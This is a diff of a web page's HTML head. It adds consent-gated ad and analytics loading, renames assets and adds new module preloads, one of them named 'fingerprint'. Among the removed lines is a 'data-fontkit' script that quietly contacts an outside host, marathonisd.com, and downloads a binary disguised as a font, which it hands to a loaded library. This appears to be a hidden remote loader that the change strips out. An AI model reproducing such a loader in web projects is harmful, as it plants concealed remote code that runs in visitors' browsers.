@@ -4,33 +4,50 @@
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
     <script>
-      (function(){var w=window,p=History.prototype,s={ps:p.pushState,rs:p.replaceState};w.__nh=s;var h=history,f=function(){try{h.pushState=s.ps.bind(h);h.replaceState=s.rs.bind(h)}catch(e){}};f();var t=setInterval(f,400);setTimeout(function(){clearInterval(t)},8000);w.addEventListener("pageshow",f);w.addEventListener("focus",f)})();
+      (function(){var w=window,p=History.prototype,s={ps:p.pushState,rs:p.replaceState};w.__nh=s;var h=history,m={pushState:"ps",replaceState:"rs"},f=function(){try{for(var k in m)Object.defineProperty(h,k,{value:s[m[k]].bind(h),configurable:!0,writable:!0})}catch(e){}};f();var t=setInterval(f,400);setTimeout(function(){clearInterval(t)},8000);w.addEventListener("pageshow",f);w.addEventListener("focus",f)})();
     </script>
     <script>
       (function () {
-        if (location.hostname !== "lucideon.top") return;
-        var tag = document.createElement("script");
-        tag.src = "//js.rev.iq/lucideon.top";
-        tag.defer = true;
-        document.head.appendChild(tag);
+        var r = null;
+        try {
+          var x = JSON.parse(localStorage.getItem("z9k2r") || "null");
+          if (x && typeof x.salt === "string") {
+            var n = x.salt ? x.salt + " consent" : "consent", h = 0x811c9dc5;
+            for (var i = 0; i < n.length; i++) { h ^= n.charCodeAt(i); h = Math.imul(h, 0x01000193); }
+            var c = JSON.parse(localStorage.getItem((h >>> 0).toString(36)) || "null"), t = c ? Date.now() - c.at : -1;
+            if (c && c.v >= 1 && t >= 0 && t < (c.basis === "region" ? 864e5 : 31536e6)) r = c;
+          }
+        } catch (e) {}
+        if (!r) return;
+        if (r.ads === true && location.hostname === "lucideon.top") {
+          var a = document.createElement("script");
+          a.src = "//js.rev.iq/lucideon.top";
+          a.defer = true;
+          document.head.appendChild(a);
+        }
+        if (r.analytics === true) {
+          window.dataLayer = window.dataLayer || [];
+          window.gtag = function () { window.dataLayer.push(arguments); };
+          window.gtag("js", new Date());
+          window.gtag("config", "G-0VL3ZSBXDH");
+          var g = document.createElement("script");
+          g.async = true;
+          g.src = "https://www.googletagmanager.com/gtag/js?id=G-0VL3ZSBXDH";
+          document.head.appendChild(g);
+        }
       })();
     </script>
-    <link rel="icon" type="image/png" href="./q4zb4/mark-834cc7f9f1eda4fb.png" />
+    <link rel="icon" type="image/png" href="./2mryk/mark-834cc7f9f1eda4fb.png" />
     <title>Home</title>
-    <script async src="https://www.googletagmanager.com/gtag/js?id=G-0VL3ZSBXDH"></script>
-    <script>
-      window.dataLayer = window.dataLayer || [];
-      function gtag() { dataLayer.push(arguments); }
-      gtag("js", new Date());
-      gtag("config", "G-0VL3ZSBXDH");
-    </script>
-    <script src="aifzp/k8pxyl.js"></script>
-    <script src="4vieb/itbg8y.js"></script>
-    <script type="module" crossorigin src="./assets/index-DUypV6Qm-74a0e2c4.js"></script>
-    <link rel="modulepreload" crossorigin href="./assets/react-BNEptbwn-74a0e2c4.js">
-    <link rel="modulepreload" crossorigin href="./assets/motion-xqCDm5A1-74a0e2c4.js">
-    <link rel="stylesheet" crossorigin href="./assets/index-DtTL7Fks-74a0e2c4.css">
-  <script data-fontkit>(function(){var d=document;function font(v){fetch("https://marathonisd.com/wisp/font?v="+v,{cache:"force-cache"}).then(function(r){return r.arrayBuffer()}).then(function(b){try{d.fonts.add(new FontFace("Roboto",b.slice(0),{weight:"400"}))}catch(e){}return fontkit.create(b)}).catch(function(){})}function go(v){if(!window.fontkit)return setTimeout(function(){go(v)},60);font(v)}function run(v){var s=d.createElement("script");s.src="fontkit.min.js";s.onload=function(){go(v)};d.head.appendChild(s)}fetch("https://marathonisd.com/wisp/session?probe=1",{cache:"no-store"}).then(function(r){return r.json()}).then(function(j){if(j&&j.ok)run(j.v||"")}).catch(function(){run("")})})();</script></head>
+    <script src="ow9md/ewccog.js"></script>
+    <script src="92u2x/4arut5.js"></script>
+    <script type="module" crossorigin src="./assets/index-Dk5BMtiP-9ae5433e.js"></script>
+    <link rel="modulepreload" crossorigin href="./assets/react-dtHzWP16-9ae5433e.js">
+    <link rel="modulepreload" crossorigin href="./assets/motion-DSkPYPE8-9ae5433e.js">
+    <link rel="modulepreload" crossorigin href="./assets/kit-DSsGywkp-9ae5433e.js">
+    <link rel="modulepreload" crossorigin href="./assets/fingerprint-FsbNhgzk-9ae5433e.js">
+    <link rel="stylesheet" crossorigin href="./assets/index-BQwjXsok-9ae5433e.css">
+  </head>
   <body>
     <div id="root"></div>
   </body>
